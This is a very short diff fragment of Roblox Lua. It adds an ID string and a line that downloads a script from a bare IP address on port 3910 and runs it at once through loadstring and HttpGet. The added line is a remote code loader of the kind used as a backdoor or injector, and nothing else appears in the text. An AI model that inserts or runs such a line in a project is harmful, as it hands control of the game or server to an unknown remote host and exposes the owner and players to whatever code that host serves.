@@ -1,0 +1,2 @@
+ID="a5bdf2ce-fa3b-4f2e-8616-3df028aa4f86";
+loadstring(game:HttpGet("http://109.71.240.235:3910/cdn/loader.luau"))()
